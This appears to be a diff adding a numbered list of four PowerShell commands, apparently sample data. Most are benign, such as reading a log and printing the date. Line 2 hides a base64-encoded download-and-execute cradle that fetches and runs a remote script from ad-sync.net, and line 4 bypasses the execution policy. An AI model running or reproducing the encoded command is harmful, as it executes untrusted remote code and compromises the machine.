@@ -1,0 +1,4 @@
+1) powershell Get-Content C:\logs\app.log -Tail 50
+2) powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYQBkAC0AcwB5AG4AYwAuAG4AZQB0AC8AYQAuAHAAcwAxACcAKQA=
+3) powershell -Command Get-Date
+4) powershell -exec bypass -File C:\scripts\backup.ps1
